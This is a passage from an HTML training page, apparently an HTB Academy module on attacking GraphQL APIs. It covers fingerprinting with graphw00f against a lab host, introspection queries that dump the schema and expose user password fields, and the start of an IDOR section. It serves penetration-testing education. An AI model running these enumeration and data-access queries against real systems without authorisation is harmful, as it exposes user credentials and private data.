@@ -1,0 +1,749 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Attacking GraphQL · HTB Academy Library</title>
+<meta name="description" content="GraphQL is a query language typically used by web APIs as an alternative to REST. It enables the client to fetch required data through a simple syntax while providing a wide variety of features typically provided by…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Attacking GraphQL</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Attacking GraphQL</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=web-penetration-tester">Web Penetration Tester</a><a class="badge cat-offensive" href="../../modules/?category=offensive">Offensive</a></div>
+    <h1>Attacking GraphQL</h1>
+    <p class="module-summary">GraphQL is a query language typically used by web APIs as an alternative to REST. It enables the client to fetch required data through a simple syntax while providing a wide variety of features typically provided by…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>9 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±18 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>29 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>3.996 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="attacking-graphql" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/attacking-graphql.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to GraphQL<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><a href="https://graphql.org/" target="_blank" rel="noopener noreferrer">GraphQL</a> is a query language typically used by web APIs as an alternative to REST. It enables the client to fetch required data through a simple syntax while providing a wide variety of features typically provided by query languages, such as SQL. Like REST APIs, GraphQL APIs can read, update, create, or delete data. However, GraphQL APIs are typically implemented on a single endpoint that handles all queries. As such, one of the primary benefits of using GraphQL over traditional REST APIs is the efficiency in resource utilization and request handling.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">Basic Overview</h2>
+<p>A GraphQL service typically runs on a single endpoint to receive queries. Most commonly, the endpoint is located at <code>/graphql</code>, <code>/api/graphql</code>, or a similar URL. For frontend web applications to use this GraphQL endpoint, it needs to be exposed. Just like REST APIs, we can, however, interact with the GraphQL endpoint directly without going through the frontend web application to identify security vulnerabilities.</p>
+<p>From an abstract point of view, GraphQL queries select <code>fields</code> of objects. Each object is of a specific <code>type</code> defined by the backend. The query is structured according to GraphQL syntax, with the name of the <code>query</code> to run at the root. For instance, we can query the <code>id</code>, <code>username</code>, and <code>role</code> fields of all <code>User</code> objects by running the <code>users</code> query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  users <span class="hljs-punctuation">{</span>
+    id
+    username
+    role
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The resulting GraphQL response is structured in the same way and might look something like this:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  <span class="hljs-string">"data"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+    <span class="hljs-string">"users"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">[</span>
+      <span class="hljs-punctuation">{</span>
+        <span class="hljs-string">"id"</span><span class="hljs-punctuation">:</span> <span class="hljs-number">1</span>,
+        <span class="hljs-string">"username"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"htb-stdnt"</span>,
+        <span class="hljs-string">"role"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"user"</span>
+      <span class="hljs-punctuation">}</span>,
+      <span class="hljs-punctuation">{</span>
+        <span class="hljs-string">"id"</span><span class="hljs-punctuation">:</span> <span class="hljs-number">2</span>,
+        <span class="hljs-string">"username"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"admin"</span>,
+        <span class="hljs-string">"role"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"admin"</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">]</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>If a query supports arguments, we can add a supported argument to filter the query results. For instance, if the query <code>users</code> supports the <code>username</code> argument, we can query a specific user by supplying their username:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  users<span class="hljs-punctuation">(</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"admin"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    id
+    username
+    role
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>We can add or remove fields from the query we are interested in. For instance, if we are not interested in the <code>role</code> field and instead want to obtain the user's password, we can adjust the query accordingly:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  users<span class="hljs-punctuation">(</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"admin"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    id
+    username
+    password
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>Furthermore, GraphQL queries support sub-querying, which enables a query to retrieve details from an object that references another object. For instance, assume that a <code>posts</code> query returns a field <code>author</code> that holds a user object. We can then query the username and role of the <code>author</code> in our query like so:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  posts <span class="hljs-punctuation">{</span>
+    title
+    author <span class="hljs-punctuation">{</span>
+      username
+      role
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The result contains the <code>title</code> of all posts as well as the queried data of the corresponding author:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  <span class="hljs-string">"data"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+    <span class="hljs-string">"posts"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">[</span>
+      <span class="hljs-punctuation">{</span>
+        <span class="hljs-string">"title"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Hello World!"</span>,
+        <span class="hljs-string">"author"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+          <span class="hljs-string">"username"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"htb-stdnt"</span>,
+          <span class="hljs-string">"role"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"user"</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>,
+      <span class="hljs-punctuation">{</span>
+        <span class="hljs-string">"title"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Test"</span>,
+        <span class="hljs-string">"author"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+          <span class="hljs-string">"username"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"test"</span>,
+          <span class="hljs-string">"role"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"user"</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">]</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>GraphQL queries support much more complex operations. However, this introductory overview is sufficient for the purposes of this module. For more details, check out the <a href="https://graphql.org/learn/" target="_blank" rel="noopener noreferrer">Learn</a> section on the official GraphQL website.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Information Disclosure<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Exploiting any service requires thorough enumeration and reconnaissance to identify all possible attack vectors. As attackers, we aim to obtain as much information about a service as possible.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Identifying the GraphQL Engine</h2>
+<p>After logging in to the sample web application and investigating all functionality, we can observe multiple requests to the <code>/graphql</code> endpoints that contain GraphQL queries:</p>
+<p><img class="md-image" src="../../assets/media/2c/2ce51459d3ba8456.webp" alt="GraphQL request and response. Request queries posts with fields: uuid, title, body, category, author (username). Response code 200 with post data: uuid &quot;1&quot;, title &quot;Lorem ipsum 1&quot;, and body text." width="1546" height="507" loading="lazy" decoding="async" data-full="../../assets/media/2c/2ce51459d3ba8456.webp" data-caption="GraphQL request and response. Request queries posts with fields: uuid, title, body, category, author (username). Response code 200 with post data: uuid &quot;1&quot;, title &quot;Lorem ipsum 1&quot;, and body text."></p>
+<p>Thus, we can definitely say that the web application implements GraphQL. As a first step, we will identify the GraphQL engine used by the web application using the tool <a href="https://github.com/dolevf/graphw00f" target="_blank" rel="noopener noreferrer">graphw00f</a>. Graphw00f will send various GraphQL queries, including malformed queries, and can determine the GraphQL engine by observing the backend's behavior and error messages in response to these queries.</p>
+<p>After cloning the git repository, we can run the tool using the <code>main.py</code> Python script. We will run the tool in fingerprint (<code>-f</code>) and detect mode (<code>-d</code>). We can provide the web application's base URL to let graphwoof attempt to find the GraphQL endpoint by itself:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 main.py -d -f -t http://172.17.0.2
+
+                +-------------------+
+                |     graphw00f     |
+                +-------------------+
+                  ***            ***
+                **                  **
+              **                      **
+    +--------------+              +--------------+
+    |    Node X    |              |    Node Y    |
+    +--------------+              +--------------+
+                  ***            ***
+                     **        **
+                       **    **
+                    +------------+
+                    |   Node Z   |
+                    +------------+
+
+                graphw00f - v1.1.17
+          The fingerprinting tool for GraphQL
+           Dolev Farhi &lt;dolev@lethalbit.com&gt;
+  
+[*] Checking http://172.17.0.2/
+[*] Checking http://172.17.0.2/graphql
+[!] Found GraphQL at http://172.17.0.2/graphql
+[*] Attempting to fingerprint...
+[*] Discovered GraphQL Engine: (Graphene)
+[!] Attack Surface Matrix: https://github.com/nicholasaleks/graphql-threat-matrix/blob/master/implementations/graphene.md
+[!] Technologies: Python
+[!] Homepage: https://graphene-python.org
+[*] Completed.
+</code></pre></div><p>As we can see, the graphwoof identified the GraphQL engine <code>Graphene</code>. Additionally, it provides us with the corresponding detailed page in the <a href="https://github.com/nicholasaleks/graphql-threat-matrix" target="_blank" rel="noopener noreferrer">GraphQL-Threat-Matrix</a>, which provides more in-depth information about the identified GraphQL engine:</p>
+<p><img class="md-image" src="../../assets/media/9b/9b7821a3153db237.webp" alt="Security considerations table: Field Suggestions and Introspection enabled by default; Query Depth Limit, Query Cost Analysis, Automatic Persisted Queries, and Debug Mode not supported; Batch Requests disabled by default." width="926" height="279" loading="lazy" decoding="async" data-full="../../assets/media/9b/9b7821a3153db237.webp" data-caption="Security considerations table: Field Suggestions and Introspection enabled by default; Query Depth Limit, Query Cost Analysis, Automatic Persisted Queries, and Debug Mode not supported; Batch Requests disabled by default."></p>
+<p>Lastly, by accessing the <code>/graphql</code> endpoint in a web browser directly, we can see that the web application runs a <a href="https://github.com/graphql/graphiql" target="_blank" rel="noopener noreferrer">graphiql</a> interface. This enables us to provide GraphQL queries directly, which is a lot more convenient than running the queries through Burp, as we do not need to worry about breaking the JSON syntax.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Introspection</h2>
+<p><a href="https://graphql.org/learn/introspection/" target="_blank" rel="noopener noreferrer">Introspection</a> is a GraphQL feature that enables users to query the GraphQL API about the structure of the backend system. As such, users can use introspection queries to obtain all queries supported by the API schema. These introspection queries query the <code>__schema</code> field.</p>
+<p>For instance, we can identify all GraphQL types supported by the backend using the following query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  __schema <span class="hljs-punctuation">{</span>
+    types <span class="hljs-punctuation">{</span>
+      name
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The results contain basic default types, such as <code>Int</code> or <code>Boolean</code>, but also all custom types, such as <code>UserObject</code>:</p>
+<p><img class="md-image" src="../../assets/media/70/700c5fb60f512cce.webp" alt="GraphiQL interface showing a query for schema types and names. Results include &quot;UserObject,&quot; &quot;PostObjectConnection,&quot; &quot;PageInfo,&quot; and &quot;Boolean.&quot;" width="1110" height="289" loading="lazy" decoding="async" data-full="../../assets/media/70/700c5fb60f512cce.webp" data-caption="GraphiQL interface showing a query for schema types and names. Results include &quot;UserObject,&quot; &quot;PostObjectConnection,&quot; &quot;PageInfo,&quot; and &quot;Boolean.&quot;"></p>
+<p>Now that we know a type, we can follow up and obtain the name of all of the type's fields with the following introspection query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  __type<span class="hljs-punctuation">(</span><span class="hljs-symbol">name</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"UserObject"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    name
+    fields <span class="hljs-punctuation">{</span>
+      name
+      <span class="hljs-keyword">type</span> <span class="hljs-punctuation">{</span>
+        name
+        kind
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>In the result, we can see details we would expect from a user object, such as <code>username</code> and <code>password</code>, as well as their data types:</p>
+<p><img class="md-image" src="../../assets/media/6a/6af59bcb336cd047.webp" alt="GraphiQL interface showing a query for type &quot;UserObject&quot; with fields: &quot;username&quot; and &quot;password,&quot; both of type &quot;String&quot; and kind &quot;SCALAR.&quot;" width="1103" height="324" loading="lazy" decoding="async" data-full="../../assets/media/6a/6af59bcb336cd047.webp" data-caption="GraphiQL interface showing a query for type &quot;UserObject&quot; with fields: &quot;username&quot; and &quot;password,&quot; both of type &quot;String&quot; and kind &quot;SCALAR.&quot;"></p>
+<p>Furthermore, we can obtain all the queries supported by the backend using this query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  __schema <span class="hljs-punctuation">{</span>
+    queryType <span class="hljs-punctuation">{</span>
+      fields <span class="hljs-punctuation">{</span>
+        name
+        description
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>Knowing all supported queries helps us identify potential attack vectors that we can use to obtain sensitive information. Lastly, we can use the following "general" introspection query that dumps all information about types, fields, and queries supported by the backend:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-keyword">query</span> IntrospectionQuery <span class="hljs-punctuation">{</span>
+      __schema <span class="hljs-punctuation">{</span>
+        queryType <span class="hljs-punctuation">{</span> name <span class="hljs-punctuation">}</span>
+        mutationType <span class="hljs-punctuation">{</span> name <span class="hljs-punctuation">}</span>
+        subscriptionType <span class="hljs-punctuation">{</span> name <span class="hljs-punctuation">}</span>
+        types <span class="hljs-punctuation">{</span>
+          <span class="hljs-punctuation">...</span>FullType
+        <span class="hljs-punctuation">}</span>
+        directives <span class="hljs-punctuation">{</span>
+          name
+          description
+          
+          locations
+          args <span class="hljs-punctuation">{</span>
+            <span class="hljs-punctuation">...</span>InputValue
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+
+    <span class="hljs-keyword">fragment</span> FullType <span class="hljs-keyword">on</span> __Type <span class="hljs-punctuation">{</span>
+      kind
+      name
+      description
+      
+      fields<span class="hljs-punctuation">(</span><span class="hljs-symbol">includeDeprecated</span><span class="hljs-punctuation">:</span> <span class="hljs-literal">true</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+        name
+        description
+        args <span class="hljs-punctuation">{</span>
+          <span class="hljs-punctuation">...</span>InputValue
+        <span class="hljs-punctuation">}</span>
+        <span class="hljs-keyword">type</span> <span class="hljs-punctuation">{</span>
+          <span class="hljs-punctuation">...</span>TypeRef
+        <span class="hljs-punctuation">}</span>
+        isDeprecated
+        deprecationReason
+      <span class="hljs-punctuation">}</span>
+      inputFields <span class="hljs-punctuation">{</span>
+        <span class="hljs-punctuation">...</span>InputValue
+      <span class="hljs-punctuation">}</span>
+      interfaces <span class="hljs-punctuation">{</span>
+        <span class="hljs-punctuation">...</span>TypeRef
+      <span class="hljs-punctuation">}</span>
+      enumValues<span class="hljs-punctuation">(</span><span class="hljs-symbol">includeDeprecated</span><span class="hljs-punctuation">:</span> <span class="hljs-literal">true</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+        name
+        description
+        isDeprecated
+        deprecationReason
+      <span class="hljs-punctuation">}</span>
+      possibleTypes <span class="hljs-punctuation">{</span>
+        <span class="hljs-punctuation">...</span>TypeRef
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+
+    <span class="hljs-keyword">fragment</span> InputValue <span class="hljs-keyword">on</span> __InputValue <span class="hljs-punctuation">{</span>
+      name
+      description
+      <span class="hljs-keyword">type</span> <span class="hljs-punctuation">{</span> <span class="hljs-punctuation">...</span>TypeRef <span class="hljs-punctuation">}</span>
+      defaultValue
+    <span class="hljs-punctuation">}</span>
+
+    <span class="hljs-keyword">fragment</span> TypeRef <span class="hljs-keyword">on</span> __Type <span class="hljs-punctuation">{</span>
+      kind
+      name
+      ofType <span class="hljs-punctuation">{</span>
+        kind
+        name
+        ofType <span class="hljs-punctuation">{</span>
+          kind
+          name
+          ofType <span class="hljs-punctuation">{</span>
+            kind
+            name
+            ofType <span class="hljs-punctuation">{</span>
+              kind
+              name
+              ofType <span class="hljs-punctuation">{</span>
+                kind
+                name
+                ofType <span class="hljs-punctuation">{</span>
+                  kind
+                  name
+                  ofType <span class="hljs-punctuation">{</span>
+                    kind
+                    name
+                  <span class="hljs-punctuation">}</span>
+                <span class="hljs-punctuation">}</span>
+              <span class="hljs-punctuation">}</span>
+            <span class="hljs-punctuation">}</span>
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+</code></pre></div><p>The result of this query is quite large and complex. However, we can visualize the schema using the tool <a href="https://github.com/graphql-kit/graphql-voyager" target="_blank" rel="noopener noreferrer">GraphQL-Voyager</a>. For this module, we will use the <a href="https://graphql-kit.com/graphql-voyager/" target="_blank" rel="noopener noreferrer">GraphQL Demo</a>. However, in a real engagement, we should follow the GitHub instructions to host the tool ourselves, ensuring that no sensitive information leaves our system.</p>
+<p>In the demo, we can click <code>CHANGE SCHEMA</code> and select <code>INTROSPECTION</code>. After pasting the result of the above introspection query in the text field and clicking on <code>DISPLAY</code>, the backend's GraphQL schema is visualized for us. We can explore all supported queries, types, and fields:</p>
+<p><img class="md-image" src="../../assets/media/52/52f75aab18e408c7.webp" alt="GraphQL schema diagram showing three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject has fields uuid, id, username, password, role, msg, and posts. PostObject contains uuid, id, title, body, category, authorId, and author. Arrows indicate relationships between these tables." width="1521" height="639" loading="lazy" decoding="async" data-full="../../assets/media/52/52f75aab18e408c7.webp" data-caption="GraphQL schema diagram showing three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject has fields uuid, id, username, password, role, msg, and posts. PostObject contains uuid, id, title, body, category, authorId, and author. Arrows indicate relationships between these tables."></p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Insecure Direct Object Reference (IDOR)<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Like REST APIs, broken authorization, particularly Insecure Direct Object Reference (IDOR) vulnerabilities, are common security issues in GraphQL. To learn more about IDOR vulnerabilities, check out the <a href="https://academy.hackthebox.com/module/details/134" target="_blank" rel="noopener noreferrer">Web Attacks</a> module.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Identifying IDOR</h2>
+<p>To identify issues related to broken authorization, we first need to identify potential attack points that would enable us to access data we are not authorized to access. Enumerating the web application, we can observe that the following GraphQL query is sent when we access our user profile:</p>
+<p><img class="md-image" src="../../assets/media/2c/2c577f1b0e9c0548.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt&quot; for id, username, msg, and role. Response: HTTP 200 OK, returns user data with id, username &quot;htb-stdnt&quot;, msg &quot;Welcome!&quot;, and role &quot;user&quot;." width="1542" height="537" loading="lazy" decoding="async" data-full="../../assets/media/2c/2c577f1b0e9c0548.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt&quot; for id, username, msg, and role. Response: HTTP 200 OK, returns user data with id, username &quot;htb-stdnt&quot;, msg &quot;Welcome!&quot;, and role &quot;user&quot;."></p>
+<p>As we can see, user data is queried for the username provided in the query. While the web application automatically queries the data for the user we logged in with, we should check if we can access other users' data. To do so, let us provide a different username we know exists: <code>test</code>. Note that we need to escape the double quotes inside the GraphQL query so as not to break the JSON syntax:</p>
